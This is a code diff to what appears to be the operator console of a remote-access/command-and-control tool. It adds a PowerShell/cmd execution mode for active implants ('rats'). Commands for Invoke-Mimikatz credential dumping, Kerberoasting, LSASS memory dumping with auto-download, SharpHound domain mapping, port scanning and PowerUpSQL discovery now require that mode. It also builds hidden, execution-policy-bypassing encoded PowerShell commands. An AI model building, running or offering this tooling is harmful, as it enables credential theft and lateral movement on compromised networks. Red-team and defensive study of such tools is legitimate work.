@@ -155,11 +155,48 @@ class RatsMixin:
                 return
             rat_id = self.rat_cache[idx]
         self.active_rat = rat_id
+        self._rat_mode = None  # reset — auto-detect or use 'mode' command
         self._update_prompt()
         ok(f"Active rat set  →  {cyan(rat_id)}")
+        info(f"Rat mode: {self._get_rat_mode()} — change with: mode ps|cmd")
 
     def complete_use(self, text, line, begidx, endidx):
         return [r for r in self.rat_cache if r.startswith(text)]
+
+    # ── mode ─────────────────────────────────────────────────────────────────
+
+    def _get_rat_mode(self):
+        """Return 'ps' or 'cmd' for the active rat."""
+        return getattr(self, '_rat_mode', None) or 'cmd'
+
+    def _need_ps_rat(self):
+        """Gate PS-only commands. Returns True if ok, False with error if not."""
+        if not self._need_rat():
+            return False
+        if self._get_rat_mode() != 'ps':
+            err("This command requires a powershell_clr rat (mode: ps)")
+            info("If this rat uses powershell_clr, run: mode ps")
+            return False
+        return True
+
+    def do_mode(self, arg):
+        """mode <ps|cmd>  —  Set execution mode for active rat (powershell_clr or os_shell)"""
+        if not self._need_rat(): return
+        m = arg.strip().lower()
+        if m in ('ps', 'powershell', 'powershell_clr', 'clr'):
+            self._rat_mode = 'ps'
+            ok("Rat mode set to ps (powershell_clr)")
+            info("PS modules enabled: mimikatz, kerberoast, sharphound, portscan, etc.")
+        elif m in ('cmd', 'os_shell', 'shell'):
+            self._rat_mode = 'cmd'
+            ok("Rat mode set to cmd (os_shell)")
+        else:
+            err("Usage: mode <ps|cmd>")
+            info("  ps   — powershell_clr rat (enables PS modules, raw script execution)")
+            info("  cmd  — os_shell rat (cmd.exe execution only)")
+
+    def complete_mode(self, text, line, begidx, endidx):
+        return [m for m in ['ps', 'cmd'] if m.startswith(text)]
 
     # ── kill ──────────────────────────────────────────────────────────────────
 
@@ -429,7 +466,7 @@ class RatsMixin:
                 cmd_parts.append(parts[i])
             i += 1
 
-        command = " ".join(cmd_parts).strip('"\'')
+        command = " ".join(cmd_parts)
         if not command:
             err("Usage: command \"<command>\"  [-w to wait for output]")
             return
@@ -856,10 +893,16 @@ class RatsMixin:
         return Path(__file__).parent.parent / "code_snippets" / "tools" / "original" / "pwsh"
 
     def _encode_ps(self, ps1_path, invocation):
-        """Read a PS1 file, append invocation, and return the full powershell -EncodedCommand string."""
-        content  = Path(ps1_path).read_text(encoding="utf-8", errors="replace")
-        script   = content + "\n" + invocation
-        enc_cmd  = base64.b64encode(script.encode("utf-16-le")).decode()
+        """Build a PS command from a PS1 file + invocation.
+
+        In ps mode (powershell_clr): returns raw script for direct CLR execution.
+        In cmd mode (os_shell): returns powershell -EncodedCommand wrapper.
+        """
+        content = Path(ps1_path).read_text(encoding="utf-8", errors="replace")
+        script  = content + "\n" + invocation
+        if self._get_rat_mode() == 'ps':
+            return script
+        enc_cmd = base64.b64encode(script.encode("utf-16-le")).decode()
         return f"powershell -w hidden -ep bypass -EncodedCommand {enc_cmd}"
 
     def _dispatch_ps(self, s, url, task_type, command, timeout=120):
@@ -873,8 +916,8 @@ class RatsMixin:
     # ── mimikatz ──────────────────────────────────────────────────────────────
 
     def do_mimikatz(self, arg):
-        """mimikatz  —  Run Invoke-Mimikatz -DumpCreds in-memory on active rat"""
-        if not self._need_rat(): return
+        """mimikatz  —  Run Invoke-Mimikatz -DumpCreds in-memory on active rat (requires mode ps)"""
+        if not self._need_ps_rat(): return
         ps1 = self._ps_tools_dir() / "Invoke-Mimikatz.ps1"
         if not ps1.exists():
             err(f"PS1 not found: {ps1}")
@@ -893,8 +936,8 @@ class RatsMixin:
     # ── kerberoast ────────────────────────────────────────────────────────────
 
     def do_kerberoast(self, arg):
-        """kerberoast [-d <domain>] [-u <user>]  —  Run Invoke-Kerberoast in-memory (Hashcat format)"""
-        if not self._need_rat(): return
+        """kerberoast [-d <domain>] [-u <user>]  —  Run Invoke-Kerberoast in-memory (requires mode ps)"""
+        if not self._need_ps_rat(): return
         ps1 = self._ps_tools_dir() / "Invoke-Kerberoast.ps1"
         if not ps1.exists():
             err(f"PS1 not found: {ps1}")
@@ -935,8 +978,8 @@ class RatsMixin:
     # ── lsass_dump ────────────────────────────────────────────────────────────
 
     def do_lsass_dump(self, arg):
-        """lsass_dump [<local_save_path>]  —  Dump LSASS to minidump and auto-download"""
-        if not self._need_rat(): return
+        """lsass_dump [<local_save_path>]  —  Dump LSASS to minidump and auto-download (requires mode ps)"""
+        if not self._need_ps_rat(): return
         ps1 = self._ps_tools_dir() / "Out-MiniDump.ps1"
         if not ps1.exists():
             err(f"PS1 not found: {ps1}")
@@ -974,8 +1017,8 @@ class RatsMixin:
     # ── sharphound ────────────────────────────────────────────────────────────
 
     def do_sharphound(self, arg):
-        """sharphound [All|DCOnly|...]  —  Run SharpHound in-memory and auto-download zip"""
-        if not self._need_rat(): return
+        """sharphound [All|DCOnly|...]  —  Run SharpHound in-memory and auto-download zip (requires mode ps)"""
+        if not self._need_ps_rat(): return
         ps1 = self._ps_tools_dir() / "Sharphound.ps1"
         if not ps1.exists():
             err(f"PS1 not found: {ps1}")
@@ -1071,8 +1114,8 @@ class RatsMixin:
     # ── portscan ──────────────────────────────────────────────────────────────
 
     def do_portscan(self, arg):
-        """portscan <hosts> <ports>  —  Run Invoke-Portscan in-memory on active rat"""
-        if not self._need_rat(): return
+        """portscan <hosts> <ports>  —  Run Invoke-Portscan in-memory on active rat (requires mode ps)"""
+        if not self._need_ps_rat(): return
         ps1 = self._ps_tools_dir() / "Invoke-Portscan.ps1"
         if not ps1.exists():
             err(f"PS1 not found: {ps1}")
@@ -1107,8 +1150,8 @@ class RatsMixin:
     # ── powerupsql ────────────────────────────────────────────────────────────
 
     def do_powerupsql(self, arg):
-        """powerupsql  —  Run PowerUpSQL domain SQL instance discovery in-memory"""
-        if not self._need_rat(): return
+        """powerupsql  —  Run PowerUpSQL domain SQL instance discovery in-memory (requires mode ps)"""
+        if not self._need_ps_rat(): return
         ps1 = self._ps_tools_dir() / "PowerUpSQL.ps1"
         if not ps1.exists():
             err(f"PS1 not found: {ps1}")
